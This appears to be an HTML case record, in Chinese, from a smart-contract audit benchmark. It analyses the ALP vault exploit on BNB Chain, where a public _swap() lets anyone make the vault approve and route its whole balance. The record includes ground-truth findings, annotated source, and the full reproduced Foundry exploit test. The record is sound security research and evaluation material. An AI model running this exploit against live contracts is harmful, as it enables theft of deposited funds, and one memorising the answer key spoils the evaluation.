+<td><a href="#snippet-1-L235">存款调度</a><br><a href="#snippet-2-L387">先收取资金</a><br><a href="#snippet-2-L396">按需兑换</a><br><a href="#snippet-1-L241">铸造份额</a></td>
+</tr>
+<tr>
+<td>redeem()</td>
+<td>redeem → _returnRedeemInDesiredTokenToUser → _swap</td>
+<td>按份额取得下游赎回资产、按需兑换和交付，最终销毁调用者份额；不足时交易回滚。</td>
+<td><a href="#snippet-3-L260">取得赎回资产</a><br><a href="#snippet-3-L261">交付路径</a><br><a href="#snippet-4-L457">可选兑换</a><br><a href="#snippet-3-L270">销毁调用者份额</a></td>
+</tr>
+<tr>
+<td>claim()</td>
+<td>claim → _claimAllTheRewardsInThisVault → _returnRewardsInPreferredToken → _swap</td>
+<td>查询用户奖励并检查持有份额；领取下游奖励，useDump 为 true 时兑换，随后更新奖励记录。</td>
+<td><a href="#snippet-5-L279">份额条件</a><br><a href="#snippet-5-L301">奖励处理</a><br><a href="#snippet-6-L476">下游领取</a><br><a href="#snippet-6-L521">可选兑换</a><br><a href="#snippet-6-L493">记录更新</a></td>
+</tr>
+<tr>
+<td>PoC 直接调用 _swap()</td>
+<td>攻击者 → 金库._swap → 1inch.unoswapTo</td>
+<td>没有入金、上层份额核销或奖励处理；直接让金库授权全部余额并向自选假池转出份额资产。</td>
+<td><a href="#snippet-7-L54">独立调用子步骤</a><br><a href="#snippet-0-L4342">使用金库全部余额</a><br><a href="#snippet-0-L4345">金库身份执行</a><br><a href="#snippet-8-L2895">扣款来源为金库</a><br><a href="#snippet-8-L2896">转入外部指定池</a></td>
+</tr>
+</tbody></table></section>
+<details data-record-type="confirmation" data-legacy-json="{&quot;date&quot;:&quot;2026-11-23&quot;,&quot;basis&quot;:&quot;user-decision&quot;,&quot;classification&quot;:&quot;classified&quot;,&quot;reason&quot;:&quot;用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。\n\n依用户明确决定追加首次配置抢占标签，仅对应新增初始化GT；原V-1及其分类事实保持。\n\n补录 ApolloXBscVault 底层金库自身的首次 owner 与资产、费率配置。实现本体在构造时已锁定。成立条件是同版本底层业务代理在初始化前已可被外部调用。底层生产实例的具体绑定和部署窗口未知。&quot;,&quot;mechanism&quot;:&quot;共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。&quot;,&quot;scope&quot;:&quot;先把两项建议补录的给添加进 GT。然后再跟我详细讨论一下待核的 Case\n补录 ApolloXBscVault 底层金库自身的首次 owner 与资产、费率配置。实现本体在构造时已锁定。成立条件是同版本底层业务代理在初始化前已可被外部调用。底层生产实例的具体绑定和部署窗口未知。&quot;}"><summary>确认记录</summary><div data-field="confirmation" data-legacy-json="{&quot;date&quot;:&quot;2026-11-23&quot;,&quot;basis&quot;:&quot;user-decision&quot;,&quot;classification&quot;:&quot;classified&quot;,&quot;reason&quot;:&quot;用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。\n\n依用户明确决定追加首次配置抢占标签，仅对应新增初始化GT；原V-1及其分类事实保持。\n\n补录 ApolloXBscVault 底层金库自身的首次 owner 与资产、费率配置。实现本体在构造时已锁定。成立条件是同版本底层业务代理在初始化前已可被外部调用。底层生产实例的具体绑定和部署窗口未知。&quot;,&quot;mechanism&quot;:&quot;共用于存款、赎回和领奖的兑换子步骤 _swap() 被声明为 public，任意调用者可绕过入金、份额销毁及奖励处理流程，直接让金库授权全部代币余额并执行自选的 1inch 指令；PoC 借假池转走金库已有份额，再正常赎回 USDT。&quot;,&quot;scope&quot;:&quot;先把两项建议补录的给添加进 GT。然后再跟我详细讨论一下待核的 Case\n补录 ApolloXBscVault 底层金库自身的首次 owner 与资产、费率配置。实现本体在构造时已锁定。成立条件是同版本底层业务代理在初始化前已可被外部调用。底层生产实例的具体绑定和部署窗口未知。&quot;}"><div data-key="date"><strong>date</strong><span data-field="confirmation" data-legacy-json="{&quot;value&quot;:&quot;2026-11-23&quot;}">2026-11-23</span></div><div data-key="basis"><strong>basis</strong><span data-field="confirmation" data-legacy-json="{&quot;value&quot;:&quot;user-decision&quot;}">user-decision</span></div><div data-key="classification"><strong>classification</strong><span data-field="confirmation" data-legacy-json="{&quot;value&quot;:&quot;classified&quot;}">classified</span></div><div data-key="reason"><strong>reason</strong><span data-field="confirmation" data-legacy-json="{&quot;value&quot;:&quot;用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。\n\n依用户明确决定追加首次配置抢占标签，仅对应新增初始化GT；原V-1及其分类事实保持。\n\n补录 ApolloXBscVault 底层金库自身的首次 owner 与资产、费率配置。实现本体在构造时已锁定。成立条件是同版本底层业务代理在初始化前已可被外部调用。底层生产实例的具体绑定和部署窗口未知。&quot;}">用户确认归入 Public Substep Workflow Bypass（公开子步骤绕过流程）。源码中的 deposit() → _getToken() → _swap()、redeem() → _returnRedeemInDesiredTokenToUser() → _swap()，以及 claim() → _claimAllTheRewardsInThisVault() → _returnRewardsInPreferredToken() → _swap() 表明，_swap 是完整业务流程共用的兑换子步骤；调用者资金转入、份额核销、奖励处理和记账由外层负责。该子步骤却为 public，允许任意账户脱离上述业务入口独立执行，且不会补齐这些配套操作。原始 ALP PoC 直接调用 _swap(ALP_APO, unoswapTo calldata)，由金库先授权固定 1inch 路由，再以金库身份执行攻击者指定的全部余额、接收者和假池路径，将已有份额转给攻击者后赎回 USDT。归类依据是可独立执行的子步骤绕过完整业务要求，不是仅凭下划线命名、public 可见性或存在跨合约调用。本条仅采用该标签；正常调用路径的交易参数范围仍需另行检查，不能据此声称仅改 internal 已完成全部安全修复。
+
+依用户明确决定追加首次配置抢占标签，仅对应新增初始化GT；原V-1及其分类事实保持。
+
+补录 ApolloXBscVault 底层金库自身的首次 owner 与资产、费率配置。实现本体在构造时已锁定。成立条件是同版本底层业务代理在初始化前已可被外部调用。底层生产实例的具体绑定和部署窗口未知。</span></div></div></details>
+<section data-record-type="primary-sources" data-legacy-json="[{&quot;label&quot;:&quot;DeFiHackLabs · ALP 原始攻击复现&quot;,&quot;url&quot;:&quot;https://github.com/SunWeb3Sec/DeFiHackLabs/blob/main/src/test/2024-03/ALP_exp.sol&quot;,&quot;detail&quot;:&quot;复现使用 BSC 区块 36,727,073，直接调用金库代理 _swap()，经假池取得 ALP_APO 份额后赎回 USDT。本地保留完整 83 行原始文件；本轮未执行复现。&quot;},{&quot;label&quot;:&quot;Sourcify · StableCoinVault 实现验证源码&quot;,&quot;url&quot;:&quot;https://sourcify.dev/server/v2/contract/56/0x1eabb7b90fac3b4143c551a02b41e741f7457efa?fields=all&quot;,&quot;detail&quot;:&quot;创建及运行时字节码均 exact_match；38 个原始源文件与冻结数据逐字节一致。实际入口为 _swap(address,bytes)，不是外部接口中的 swap()。&quot;},{&quot;label&quot;:&quot;Sourcify · PoC 金库代理解析&quot;,&quot;url&quot;:&quot;https://sourcify.dev/server/v2/contract/56/0xD188492217F09D18f2B0ecE3F8948015981e961a?fields=all&quot;,&quot;detail&quot;:&quot;本轮查询解析为 EIP1967Proxy，当前实现为候选 StableCoinVault 地址。当前映射不代替攻击块历史槽位核验；历史 RPC 查询失败，未据此声称已独立确认攻击时映射。&quot;},{&quot;label&quot;:&quot;Sourcify · 1inch AggregationRouterV5 验证源码&quot;,&quot;url&quot;:&quot;https://sourcify.dev/server/v2/contract/56/0x1111111254eeb25477b68fb85ed929f73a960582?fields=all&quot;,&quot;detail&quot;:&quot;对应真实交易中获得授权的路由地址；核对 _unoswap() 将 caller() 的输入代币 transferFrom 到首个池地址的路径。&quot;},{&quot;label&quot;:&quot;原始 PoC 所附攻击交易&quot;,&quot;url&quot;:&quot;https://app.blocksec.com/explorer/tx/bsc/0x9983ca8eaee9ee69629f74537eaf031272af75f1e5a7725911d8b06df17c67ca&quot;,&quot;detail&quot;:&quot;已保存 BNB Chain RPC 成功交易回执：区块 36,727,074，日志显示金库对固定路由建立授权，随后 ALP_APO 从金库转到攻击合约。此处不将回执等同于已重放或完整 trace。&quot;},{&quot;label&quot;:&quot;候选记录所附原始来源&quot;,&quot;url&quot;:&quot;https://web3sec.notion.site/c582b99cd7a84be48d972ca2126a2a1f?v=4671590619bd4b2ab16a15256e4fbba1&amp;p=da0734ed5ebb4d1f8d8dd1bc635ad541&amp;pm=s&quot;,&quot;detail&quot;:&quot;保留候选登记的原始事件来源，便于追溯。分析以已核对的源码、公开 PoC 与交易回执为依据。&quot;}]"><h2>主要来源</h2><ul><li data-legacy-json="{&quot;label&quot;:&quot;DeFiHackLabs · ALP 原始攻击复现&quot;,&quot;url&quot;:&quot;https://github.com/SunWeb3Sec/DeFiHackLabs/blob/main/src/test/2024-03/ALP_exp.sol&quot;,&quot;detail&quot;:&quot;复现使用 BSC 区块 36,727,073，直接调用金库代理 _swap()，经假池取得 ALP_APO 份额后赎回 USDT。本地保留完整 83 行原始文件；本轮未执行复现。&quot;}"><a href="https://github.com/SunWeb3Sec/DeFiHackLabs/blob/main/src/test/2024-03/ALP_exp.sol">DeFiHackLabs · ALP 原始攻击复现</a><p>复现使用 BSC 区块 36,727,073，直接调用金库代理 _swap()，经假池取得 ALP_APO 份额后赎回 USDT。本地保留完整 83 行原始文件；本轮未执行复现。</p></li><li data-legacy-json="{&quot;label&quot;:&quot;Sourcify · StableCoinVault 实现验证源码&quot;,&quot;url&quot;:&quot;https://sourcify.dev/server/v2/contract/56/0x1eabb7b90fac3b4143c551a02b41e741f7457efa?fields=all&quot;,&quot;detail&quot;:&quot;创建及运行时字节码均 exact_match；38 个原始源文件与冻结数据逐字节一致。实际入口为 _swap(address,bytes)，不是外部接口中的 swap()。&quot;}"><a href="https://sourcify.dev/server/v2/contract/56/0x1eabb7b90fac3b4143c551a02b41e741f7457efa?fields=all">Sourcify · StableCoinVault 实现验证源码</a><p>创建及运行时字节码均 exact_match；38 个原始源文件与冻结数据逐字节一致。实际入口为 _swap(address,bytes)，不是外部接口中的 swap()。</p></li><li data-legacy-json="{&quot;label&quot;:&quot;Sourcify · PoC 金库代理解析&quot;,&quot;url&quot;:&quot;https://sourcify.dev/server/v2/contract/56/0xD188492217F09D18f2B0ecE3F8948015981e961a?fields=all&quot;,&quot;detail&quot;:&quot;本轮查询解析为 EIP1967Proxy，当前实现为候选 StableCoinVault 地址。当前映射不代替攻击块历史槽位核验；历史 RPC 查询失败，未据此声称已独立确认攻击时映射。&quot;}"><a href="https://sourcify.dev/server/v2/contract/56/0xD188492217F09D18f2B0ecE3F8948015981e961a?fields=all">Sourcify · PoC 金库代理解析</a><p>本轮查询解析为 EIP1967Proxy，当前实现为候选 StableCoinVault 地址。当前映射不代替攻击块历史槽位核验；历史 RPC 查询失败，未据此声称已独立确认攻击时映射。</p></li><li data-legacy-json="{&quot;label&quot;:&quot;Sourcify · 1inch AggregationRouterV5 验证源码&quot;,&quot;url&quot;:&quot;https://sourcify.dev/server/v2/contract/56/0x1111111254eeb25477b68fb85ed929f73a960582?fields=all&quot;,&quot;detail&quot;:&quot;对应真实交易中获得授权的路由地址；核对 _unoswap() 将 caller() 的输入代币 transferFrom 到首个池地址的路径。&quot;}"><a href="https://sourcify.dev/server/v2/contract/56/0x1111111254eeb25477b68fb85ed929f73a960582?fields=all">Sourcify · 1inch AggregationRouterV5 验证源码</a><p>对应真实交易中获得授权的路由地址；核对 _unoswap() 将 caller() 的输入代币 transferFrom 到首个池地址的路径。</p></li><li data-legacy-json="{&quot;label&quot;:&quot;原始 PoC 所附攻击交易&quot;,&quot;url&quot;:&quot;https://app.blocksec.com/explorer/tx/bsc/0x9983ca8eaee9ee69629f74537eaf031272af75f1e5a7725911d8b06df17c67ca&quot;,&quot;detail&quot;:&quot;已保存 BNB Chain RPC 成功交易回执：区块 36,727,074，日志显示金库对固定路由建立授权，随后 ALP_APO 从金库转到攻击合约。此处不将回执等同于已重放或完整 trace。&quot;}"><a href="https://app.blocksec.com/explorer/tx/bsc/0x9983ca8eaee9ee69629f74537eaf031272af75f1e5a7725911d8b06df17c67ca">原始 PoC 所附攻击交易</a><p>已保存 BNB Chain RPC 成功交易回执：区块 36,727,074，日志显示金库对固定路由建立授权，随后 ALP_APO 从金库转到攻击合约。此处不将回执等同于已重放或完整 trace。</p></li><li data-legacy-json="{&quot;label&quot;:&quot;候选记录所附原始来源&quot;,&quot;url&quot;:&quot;https://web3sec.notion.site/c582b99cd7a84be48d972ca2126a2a1f?v=4671590619bd4b2ab16a15256e4fbba1&amp;p=da0734ed5ebb4d1f8d8dd1bc635ad541&amp;pm=s&quot;,&quot;detail&quot;:&quot;保留候选登记的原始事件来源，便于追溯。分析以已核对的源码、公开 PoC 与交易回执为依据。&quot;}"><a href="https://web3sec.notion.site/c582b99cd7a84be48d972ca2126a2a1f?v=4671590619bd4b2ab16a15256e4fbba1&amp;p=da0734ed5ebb4d1f8d8dd1bc635ad541&amp;pm=s">候选记录所附原始来源</a><p>保留候选登记的原始事件来源，便于追溯。分析以已核对的源码、公开 PoC 与交易回执为依据。</p></li></ul></section>
+<section data-record-type="source-snippets"><h2>登记源码片段与逐行注释</h2>
+<article id="snippet-0" data-record-type="snippet" data-snippet-index="0" data-source-file="MainContractFlattened.sol" data-start="4335" data-end="4353" data-legacy-json="{&quot;file&quot;:&quot;MainContractFlattened.sol&quot;,&quot;contract&quot;:&quot;BasePortfolioV2 · 可独立调用的兑换子步骤&quot;,&quot;start&quot;:4335,&quot;end&quot;:4353,&quot;notes&quot;:[{&quot;from&quot;:4338,&quot;contains&quot;:&quot;) public returns&quot;,&quot;title&quot;:&quot;业务子步骤被公开&quot;,&quot;text&quot;:&quot;任何账户均可独立调用；没有要求先入金、核算赎回份额或处理奖励权益。&quot;},{&quot;from&quot;:4342,&quot;contains&quot;:&quot;tokenForSwap.balanceOf(address(this))&quot;,&quot;title&quot;:&quot;授权金库全部余额&quot;,&quot;text&quot;:&quot;approve 的资产持有人是金库／代理，额度取其当前余额，与调用者本次业务金额没有绑定。&quot;},{&quot;from&quot;:4345,&quot;contains&quot;:&quot;address(oneInchAggregatorAddress).call&quot;,&quot;title&quot;:&quot;以金库身份执行外部指令&quot;,&quot;text&quot;:&quot;tokenForSwap 与 aggregatorData 由外部指定。1inch 看到的调用者是金库，攻击者可以借此指挥金库资金的路由。&quot;,&quot;to&quot;:4346},{&quot;from&quot;:4349,&quot;contains&quot;:&quot;succ,&quot;,&quot;title&quot;:&quot;只要求调用成功&quot;,&quot;text&quot;:&quot;后续仅解码返回的 uint256；该子步骤没有独立补齐入金、份额销毁或奖励记账，也没有核验实际兑换所得。&quot;}]}"><h3>MainContractFlattened.sol:4335-4353</h3>
+<a href="../buggy/MainContractFlattened.sol#L4335">打开登记源码行 4335–4353</a>
+<span class="source-line" id="snippet-0-L4335"><span class="line-no">4335</span>  function _swap(</span>
+<span class="source-line" id="snippet-0-L4336"><span class="line-no">4336</span>    IERC20 tokenForSwap,</span>
+<span class="source-line" id="snippet-0-L4337"><span class="line-no">4337</span>    bytes memory aggregatorData</span>
+<span class="source-line" id="snippet-0-L4338"><span class="line-no">4338</span>  ) public returns (uint256) {</span>
+<span class="source-line" id="snippet-0-L4339"><span class="line-no">4339</span>    SafeERC20.forceApprove(</span>
+<span class="source-line" id="snippet-0-L4340"><span class="line-no">4340</span>      tokenForSwap,</span>
+<span class="source-line" id="snippet-0-L4341"><span class="line-no">4341</span>      oneInchAggregatorAddress,</span>
+<span class="source-line" id="snippet-0-L4342"><span class="line-no">4342</span>      tokenForSwap.balanceOf(address(this))</span>
+<span class="source-line" id="snippet-0-L4343"><span class="line-no">4343</span>    );</span>
+<span class="source-line" id="snippet-0-L4344"><span class="line-no">4344</span>    // slither-disable-next-line low-level-calls</span>
+<span class="source-line" id="snippet-0-L4345"><span class="line-no">4345</span>    (bool succ, bytes memory data) = address(oneInchAggregatorAddress).call(</span>
+<span class="source-line" id="snippet-0-L4346"><span class="line-no">4346</span>      aggregatorData</span>
+<span class="source-line" id="snippet-0-L4347"><span class="line-no">4347</span>    );</span>
+<span class="source-line" id="snippet-0-L4348"><span class="line-no">4348</span>    require(</span>
+<span class="source-line" id="snippet-0-L4349"><span class="line-no">4349</span>      succ,</span>
+<span class="source-line" id="snippet-0-L4350"><span class="line-no">4350</span>      &quot;Aggregator failed to swap, please update your block_number when running hardhat test&quot;</span>
+<span class="source-line" id="snippet-0-L4351"><span class="line-no">4351</span>    );</span>
+<span class="source-line" id="snippet-0-L4352"><span class="line-no">4352</span>    return abi.decode(data, (uint256));</span>
+<span class="source-line" id="snippet-0-L4353"><span class="line-no">4353</span>  }</span>
+<aside data-record-type="snippet-note" data-from="4338" data-to="None" data-contains=") public returns" data-legacy-json="{&quot;from&quot;:4338,&quot;contains&quot;:&quot;) public returns&quot;,&quot;title&quot;:&quot;业务子步骤被公开&quot;,&quot;text&quot;:&quot;任何账户均可独立调用；没有要求先入金、核算赎回份额或处理奖励权益。&quot;}"><a href="#snippet-0-L4338">行 4338–4338</a> <strong>业务子步骤被公开</strong><p>任何账户均可独立调用；没有要求先入金、核算赎回份额或处理奖励权益。</p></aside>
+<aside data-record-type="snippet-note" data-from="4342" data-to="None" data-contains="tokenForSwap.balanceOf(address(this))" data-legacy-json="{&quot;from&quot;:4342,&quot;contains&quot;:&quot;tokenForSwap.balanceOf(address(this))&quot;,&quot;title&quot;:&quot;授权金库全部余额&quot;,&quot;text&quot;:&quot;approve 的资产持有人是金库／代理，额度取其当前余额，与调用者本次业务金额没有绑定。&quot;}"><a href="#snippet-0-L4342">行 4342–4342</a> <strong>授权金库全部余额</strong><p>approve 的资产持有人是金库／代理，额度取其当前余额，与调用者本次业务金额没有绑定。</p></aside>
+<aside data-record-type="snippet-note" data-from="4345" data-to="4346" data-contains="address(oneInchAggregatorAddress).call" data-legacy-json="{&quot;from&quot;:4345,&quot;contains&quot;:&quot;address(oneInchAggregatorAddress).call&quot;,&quot;title&quot;:&quot;以金库身份执行外部指令&quot;,&quot;text&quot;:&quot;tokenForSwap 与 aggregatorData 由外部指定。1inch 看到的调用者是金库，攻击者可以借此指挥金库资金的路由。&quot;,&quot;to&quot;:4346}"><a href="#snippet-0-L4345">行 4345–4346</a> <strong>以金库身份执行外部指令</strong><p>tokenForSwap 与 aggregatorData 由外部指定。1inch 看到的调用者是金库，攻击者可以借此指挥金库资金的路由。</p></aside>
+<aside data-record-type="snippet-note" data-from="4349" data-to="None" data-contains="succ," data-legacy-json="{&quot;from&quot;:4349,&quot;contains&quot;:&quot;succ,&quot;,&quot;title&quot;:&quot;只要求调用成功&quot;,&quot;text&quot;:&quot;后续仅解码返回的 uint256；该子步骤没有独立补齐入金、份额销毁或奖励记账，也没有核验实际兑换所得。&quot;}"><a href="#snippet-0-L4349">行 4349–4349</a> <strong>只要求调用成功</strong><p>后续仅解码返回的 uint256；该子步骤没有独立补齐入金、份额销毁或奖励记账，也没有核验实际兑换所得。</p></aside>
+<!-- fixed-version:start -->
+<section id="fixed-version" data-record-type="detail-field" data-field="fixedVersion">
+<h2>修复代码来源</h2>
+<p>未找到公开修复</p>
+</section><!-- fixed-version:end -->
+<!-- evaluation-reference:start -->
+<section id="evaluation-reference" data-record-type="evaluation-reference"><h2>Judge 漏洞参考</h2>
+<p>格式 v1 · 内容修订 4；agent 核验与人工复核分别记录。</p>
+<h3>V-1</h3>
+<p>_swap(tokenForSwap,aggregatorData) 是 public，作为 deposit/redeem/claim 的兑换子步骤也能被外部独立调用。该函数以金库身份授权固定聚合器使用所持 token，并按调用者自选 calldata 发起调用，却不要求先完成上层入金、份额核销或奖励结算；恶意路由可将金库现有资产转出。公开 PoC 使用份额资产和伪池，再走正常赎回兑现；复现源码/跨合约版本需与固定登记范围区分。</p>
+<p>核验状态：source_checked；核验者：Codex/poc_relocation_v1。</p>
+<p>inference / validity：兑换应绑定上层 deposit/redeem/claim 的实际金额、权益和流程，是由共享内部调用关系及子步骤单独执行时仍管理全部金库余额推断；具体 PoC 利用依赖聚合器数据与接收合约行为。</p>
+<details><summary>位置与证据</summary>
+<p>root_cause：<a href="../buggy/MainContractFlattened.sol#L4335">buggy/MainContractFlattened.sol:4335–4353</a> _swap(IERC20,bytes)</p>
+<p>affected_operation：<a href="../buggy/AggregationRouterV5.sol#L2888">buggy/AggregationRouterV5.sol:2888–2900</a> unoswapTo(...)</p>
+<p>E-code-1 · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 4335–4353</a></p><pre><code>  function _swap(
+    IERC20 tokenForSwap,
+    bytes memory aggregatorData
+  ) public returns (uint256) {
+    SafeERC20.forceApprove(
+      tokenForSwap,
+      oneInchAggregatorAddress,
+      tokenForSwap.balanceOf(address(this))
+    );
+    // slither-disable-next-line low-level-calls
+    (bool succ, bytes memory data) = address(oneInchAggregatorAddress).call(
+      aggregatorData
+    );
+    require(
+      succ,
+      &quot;Aggregator failed to swap, please update your block_number when running hardhat test&quot;
+    );
+    return abi.decode(data, (uint256));
+  }</code></pre>
+<p>E-code-2 · secondary：<a href="../description/assets/ALP_exp.sol">冻结材料 38–83</a></p><pre><code>contract ContractTest is Test {
+    IERC20 constant USDT = Alp(0x55d398326f99059fF775485246999027B3197955);
+    Alp constant ALP_APO = Alp(0x9Ad45D46e2A2ca19BBB5D5a50Df319225aD60e0d);
+    Vun constant VUN = Vun(0xD188492217F09D18f2B0ecE3F8948015981e961a);
+    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);
+
+    function setUp() external {
+        cheats.createSelectFork(&quot;bsc&quot;, 36_727_073);
+        deal(address(USDT), address(this), 0);
+    }
+
+    function testExploit() external {
+        emit log_named_decimal_uint(&quot;[End] Attacker USDT before exploit&quot;, USDT.balanceOf(address(this)), 18);
+        uint256 VUN_balance = ALP_APO.balanceOf(address(VUN));
+        uint256[] memory pools = new uint256[](1);
+        pools[0] = uint256(1_457_847_883_966_391_224_294_152_661_087_436_089_985_854_139_374_837_306_518); // translate into hex,contain your address
+        VUN._swap(
+            address(ALP_APO),
+            abi.encodeWithSignature(
+                &quot;unoswapTo(address,address,uint256,uint256,uint256[])&quot;,
+                address(this),
+                address(ALP_APO),
+                VUN_balance,
+                0,
+                pools
+            )
+        );
+        ALP_APO.maxRedeem(address(this));
+        ALP_APO.approve(address(ALP_APO), VUN_balance);
+        RedeemData memory r;
+        r.amount = VUN_balance;
+        r.receiver = address(this);
+        r.apolloXRedeemData.alpTokenOut = address(USDT);
+        r.apolloXRedeemData.minOut = 0;
+        r.apolloXRedeemData.tokenOut = address(USDT);
+        r.apolloXRedeemData.aggregatorData = &quot;&quot;;
+        ALP_APO.redeem(VUN_balance, r);
+        emit log_named_decimal_uint(&quot;[End] Attacker USDT balance after exploit&quot;, USDT.balanceOf(address(this)), 18);
+    }
+
+    function swap(uint256 a, uint256 b, address c, bytes memory d) external {}
+
+    function getReserves() public view returns (uint256, uint256, uint256) {
+        return (1, 1, block.timestamp);
+    }
+}</code></pre>
+<p>E-code-3 · source：<a href="../buggy/AggregationRouterV5.sol">冻结材料 2888–2900</a></p><pre><code>            default {
+                if callvalue() {
+                    mstore(0, 0x1841b4e100000000000000000000000000000000000000000000000000000000)  // InvalidMsgValue()
+                    revert(0, 4)
+                }
+
+                mstore(emptyPtr, _TRANSFER_FROM_CALL_SELECTOR)
+                mstore(add(emptyPtr, 0x4), caller())
+                mstore(add(emptyPtr, 0x24), and(rawPair, _ADDRESS_MASK))
+                mstore(add(emptyPtr, 0x44), amount)
+                validateERC20Transfer(
+                    call(gas(), srcToken, 0, emptyPtr, 0x64, 0, 0x20)
+                )</code></pre>
+<p>E-analysis · secondary：<a href="../description/assets/evaluation-reference/r1/analysis-1.txt">冻结材料 5–5</a></p><pre><code>独立执行时，调用者可选择 tokenForSwap 和整个 aggregatorData。_swap() 首先以金库身份将该代币的全部当前余额授权给 oneInchAggregatorAddress，随后以金库身份对同一聚合器执行低级 call。资金来源是金库已有余额，而非本次调用者已转入或凭份额取得的金额。</code></pre>
+</details>
+<h3>AC-INIT-STABLECOIN-01</h3>
+<p>StableCoinVault.initialize()仅以initializer限制初始化状态，未认证首次调用者。它经BasePortfolioV2._initialize()将调用者设为owner，并将调用者提供的非零apolloXBscVaultAddr设为底层金库。父类构造函数已通过_disableInitializers()禁止直接初始化实现合约；本问题要求实际业务代理存在尚未初始化且可被外部抢先调用的窗口。第三方若先完成初始化，可取得owner和金库配置控制，阻止合法方随后初始化；后续升级及金库分配比例受其管理。若用户继续存款且分配比例非零、恶意金库兼容相关调用，资金可能被导向恶意金库。按给定源码审计口径纳入GT；未证实历史代理暴露过窗口或发生过此类资产损失。</p>
+<p>核验状态：human_reviewed；核验者：user。</p>
+<p>inference / validity：正式业务代理的初始管理员和底层金库应由可信部署或配置主体建立；该入口未认证此主体。用户明确接受这一条件性首次配置抢占并要求纳入GT。</p>
+<p>unknown / exploitability：必须存在协议实际采用、尚未初始化且允许外部调用的代理，并由攻击者先成功执行。原子创建初始化或已经初始化的代理不受本路径影响。实现合约构造函数的禁用保护有效，不能把可初始化代理与可直接初始化实现混淆；历史代理部署顺序与窗口未核实。</p>
+<p>unknown / impact：将后续存款导向恶意金库还需要用户继续使用被接管代理、目标金库兼容name与deposit等调用、配置非零分配比例且交易成功。本次未执行EVM或链上PoC，未核实实际资金损失；管理权接管及其下游效果是同一根因，不拆成多条GT。</p>
+<p>inference / localization：本条独立于原V-1的public _swap业务子步骤绕过；新增初始化GT不会把未报告_swap根因的结果改记为原V-1命中。</p>
+<details><summary>位置与证据</summary>
+<p>root_cause：<a href="../buggy/MainContractFlattened.sol#L4474">buggy/MainContractFlattened.sol:4474–4487</a> initialize</p>
+<p>context：<a href="../buggy/MainContractFlattened.sol#L3881">buggy/MainContractFlattened.sol:3881–3883</a> constructor</p>
+<p>context：<a href="../buggy/MainContractFlattened.sol#L3885">buggy/MainContractFlattened.sol:3885–3894</a> _initialize</p>
+<p>context：<a href="../buggy/MainContractFlattened.sol#L1272">buggy/MainContractFlattened.sol:1272–1274</a> __Ownable_init_unchained</p>
+<p>context：<a href="../buggy/MainContractFlattened.sol#L1149">buggy/MainContractFlattened.sol:1149–1164</a> initializer</p>
+<p>affected_operation：<a href="../buggy/MainContractFlattened.sol#L3897">buggy/MainContractFlattened.sol:3897–3897</a> _authorizeUpgrade</p>
+<p>affected_operation：<a href="../buggy/MainContractFlattened.sol#L3970">buggy/MainContractFlattened.sol:3970–3979</a> setVaultAllocations</p>
+<p>affected_operation：<a href="../buggy/MainContractFlattened.sol#L4207">buggy/MainContractFlattened.sol:4207–4239</a> _diversify</p>
+<p>E-initialize · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 4474–4487</a></p><pre><code>  function initialize(
+    string memory name_,
+    string memory symbol_,
+    address apolloXBscVaultAddr
+  ) public initializer {
+    BasePortfolioV2._initialize(name_, symbol_);
+
+    require(
+      apolloXBscVaultAddr != address(0),
+      &quot;apolloXBscVaultAddr cannot be zero&quot;
+    );
+
+    vaults = [AbstractVaultV2(ApolloXBscVault(apolloXBscVaultAddr))];
+  }</code></pre>
+<p>E-constructor · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 3881–3883</a></p><pre><code>  constructor() {
+    _disableInitializers();
+  }</code></pre>
